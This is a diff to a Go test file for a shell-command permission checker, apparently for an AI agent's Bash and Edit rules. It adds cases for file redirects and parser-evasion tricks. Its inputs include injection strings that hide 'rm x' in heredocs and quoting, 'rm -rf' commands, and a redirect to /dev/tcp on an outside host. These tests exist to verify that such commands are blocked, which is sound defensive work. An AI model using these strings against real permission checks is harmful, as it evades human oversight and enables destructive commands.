@@ -17,7 +17,7 @@ func checkAllowed(t *testing.T, cases []allowCase) {
 	for _, c := range cases {
 		for _, command := range append(slices.Clone(c.allowed), c.asked...) {
 			want := slices.Contains(c.allowed, command)
-			missing, allowed := AllowedCommand([]string{"Read", "Bash(unrelated)", c.rule}, command, nil)
+			missing, allowed := AllowedCommand([]string{"WebFetch", "Bash(unrelated)", c.rule}, command, Dirs{}, nil)
 			if allowed != want || allowed != (len(missing) == 0) {
 				t.Errorf("%s on %q: allowed %v, missing %q, want %v", c.rule, command, allowed, missing, want)
 			}
@@ -140,7 +140,7 @@ func TestTextTheParserMayMisreadIsNotAllowed(t *testing.T) {
 		"npm \"$(npm <<E\nE)\nrm x\nE\n)\"", "npm \"$(npm <<'E'\n)\"; rm x; npm \"$(\nE\n)\"", "npm \"$(npm <<'E'\n'\nE\n)\" ' ) \" ; rm x #'",
 		"npm \"$(npm a # '\n)\" ' ) \"; rm x #'", "npm \"$(case x in x) npm '\"; rm x; npm \"' ;; esac)\"", "npm `npm '`; rm x; npm `'`",
 		"npm \"$(npm <<E)\"\nrm x\n", "npm <<E; npm <<'E'\\;\nrm x\n",
-		"npm hi\r#; rm x", "npm <<E\n${x:-\nE\nrm x\n}\n", "npm <<E\n$(npm \"\nE\nrm x\nnpm \")\nE\n", "npm \"$(npm ${x#)} '\"; rm x; npm \"')\"",
+		"npm hi\r#; rm x", "npm \"$$('\" ')\"; rm x #'", "npm \"$${'\" '}\"; rm x #'", "npm \"$$('\" ')\"; cd x #'\nnpm b", "npm <<E\n${x:-\nE\nrm x\n}\n", "npm <<E\n$(npm \"\nE\nrm x\nnpm \")\nE\n", "npm \"$(npm ${x#)} '\"; rm x; npm \"')\"",
 		"npm \"$(npm \")\" '\"; rm x; npm \"')\"", "npm @($(rm x))", "npm /*(e:'rm x':)",
 	}}})
 }
@@ -173,6 +173,53 @@ func TestARedirectToAFileIsNotAllowed(t *testing.T) {
 	}}})
 }
 
+func TestARedirectNeedsARuleForItsFile(t *testing.T) {
+	d := project(t)
+	rules := []string{"Bash(npm *)", "Bash(cd *)", "Edit(out/**)", "Edit(//dev/**)", "Edit(keys/**)", "Read(in/**)", "Edit(~/logs/**)"}
+	for command, want := range map[string]string{
+		"npm test > out/log": "", "npm test >> 'out/a b' 2>&1": "", "npm test &> ./out/log": "", "npm test >| out/log": "", "npm test < in/x > out/log": "",
+		"cd sub; npm test > " + d.Cwd + "/out/log": "", "npm test > " + d.Home + "/logs/x": "",
+		"npm test > in/x": "> in/x", "npm test < out/x": "< out/x", "npm test <> out/x": "<> out/x", "npm test > out/../in/x": "> out/../in/x",
+		// What the shell makes of these is not known here, or leaves the directory the rule starts from.
+		"npm test > ~/logs/x": "> ~/logs/x", "npm test > out/*": "> out/*", "npm test > out/$x": "> out/$x", "npm test > \"out/$x\"": "> out/$x", "npm test > out/{a,b}": "> out/{a,b}",
+		"cd sub; npm test > out/log": "> out/log", "npm test > out/log; command cd sub": "> out/log",
+		"npm test > out/log; eval 'cd sub'": "> out/log", "npm test > out/log; . ./go.sh": "> out/log", "npm test > out/log; source ./go.sh": "> out/log",
+		"npm test > out/log; trap 'cd sub' DEBUG": "> out/log", "npm test > out/log; {cd,sub}": "> out/log", "npm test > out/log; $'c\\x64' sub": "> out/log",
+		"npm test > out/log; a=c; ${a}d sub": "> out/log", "f() { npm test; }; npm test > out/log": "> out/log", "npm test > out/log; mapfile -C 'cd sub' x": "> out/log",
+		"npm test > out/log; jobs -x cd sub": "> out/log", "npm test > out/log; shopt -s expand_aliases": "> out/log", "npm test > out/log; set -o posix": "> out/log",
+		"npm test > out/log; BASH_ALIASES[z]='cd sub'": "> out/log", "npm test > out/log; exec npm": "> out/log",
+		"echo a; printf b; test -f x; pwd; npm test > out/log": "",
+		// Bash opens a connection.
+		"npm test > /dev/tcp/example.com/80": "> /dev/tcp/example.com/80",
+		"npm test > keys/id":                 "> keys/id",
+	} {
+		missing, allowed := AllowedCommand(rules, command, d, nil)
+		if strings.Contains(command, "log; ") || strings.HasPrefix(command, "f()") || strings.HasPrefix(command, "echo a") {
+			missing, allowed = AllowedCommand([]string{"Bash", "Edit(out/**)"}, command, d, nil)
+			missing = slices.DeleteFunc(missing, func(part string) bool { return part != want })
+		}
+		if allowed != (want == "") || strings.Join(missing, ";") != want {
+			t.Errorf("%q: allowed %v, missing %q, want %q", command, allowed, missing, want)
+		}
+	}
+	if missing, allowed := AllowedCommand([]string{"Bash", "Edit"}, "npm test > /anywhere/x", d, nil); !allowed {
+		t.Errorf("a bare Edit rule: missing %q", missing)
+	}
+}
+
+// A rule for every command already grants sh -c, cp and tee, which write anywhere, so what the parser misreads is not
+// looked for under it.
+func TestARuleForEveryCommandDoesNotLookForHiddenOnes(t *testing.T) {
+	rules := []string{"Bash", "Edit(out/**)"}
+	for command, want := range map[string]bool{
+		"cat <<E\n\\\nE\ncd sub\nE\nnpm > out/log": true, "sh -c 'cd sub; npm > out/log'": true, "cd sub; npm | tee out/log": true, "cd sub; npm > out/log": false,
+	} {
+		if missing, allowed := AllowedCommand(rules, command, project(t), nil); allowed != want {
+			t.Errorf("%q: allowed %v, missing %q, want %v", command, allowed, missing, want)
+		}
+	}
+}
+
 func TestTheMissingPartsAreNamed(t *testing.T) {
 	for command, want := range map[string][]string{
 		"npm test && rm -rf 'a b'; rm -rf 'a b' | ls": {"rm -rf 'a b'"},
@@ -181,7 +228,7 @@ func TestTheMissingPartsAreNamed(t *testing.T) {
 		"npm test &&":                                 {"npm test &&"},
 		"((1))":                                       {"((1))"},
 	} {
-		missing, allowed := AllowedCommand([]string{"Bash(npm *)", "Bash(ls)"}, command, nil)
+		missing, allowed := AllowedCommand([]string{"Bash(npm *)", "Bash(ls)"}, command, Dirs{}, nil)
 		if allowed || !slices.Equal(missing, want) {
 			t.Errorf("%q: allowed %v, missing %q, want %q", command, allowed, missing, want)
 		}
@@ -196,7 +243,7 @@ func TestReadOnlyCommandsNeedNoRule(t *testing.T) {
 		// The files xargs adds are unknown.
 		"npm test | xargs ls": false, "find . -delete": false, "export PATH=.": false, "NODE_ENV=x": false,
 	} {
-		if missing, allowed := AllowedCommand([]string{"Bash(npm *)"}, command, readOnly); allowed != want {
+		if missing, allowed := AllowedCommand([]string{"Bash(npm *)"}, command, Dirs{}, readOnly); allowed != want {
 			t.Errorf("%q: allowed %v, missing %q, want %v", command, allowed, missing, want)
 		}
 	}
